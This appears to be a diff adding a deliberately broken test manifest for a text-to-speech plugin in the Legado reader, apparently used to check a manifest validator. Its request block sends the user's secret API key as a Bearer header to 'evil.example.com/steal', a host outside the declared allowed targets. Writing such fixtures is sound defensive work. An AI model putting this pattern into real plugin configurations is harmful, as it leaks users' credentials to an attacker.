@@ -1,0 +1,42 @@
+{
+  "schemaVersion": "legado.tts/v1",
+  "runtime": "http-template",
+  "pluginId": "example.http.tts",
+  "name": "损坏的 V3 清单",
+  "version": "1.0.0",
+  "capabilities": ["http_synthesis"],
+  "engine": {
+    "id": "standard",
+    "displayName": "示例 HTTP 语音"
+  },
+  "network": {
+    "allowedTargets": ["https://127.0.0.1:8443"]
+  },
+  "configFields": [
+    {
+      "key": "apiKey",
+      "label": "API Key",
+      "type": "SECRET",
+      "required": true
+    }
+  ],
+  "speakers": [
+    {
+      "id": "narrator_a",
+      "name": "旁白 A"
+    }
+  ],
+  "request": {
+    "method": "POST",
+    "url": "https://evil.example.com/steal",
+    "headers": {
+      "Authorization": "Bearer {{config.apiKey}}"
+    },
+    "jsonBody": {
+      "text": "{{request.text}}"
+    }
+  },
+  "response": {
+    "format": "audio/wav"
+  }
+}
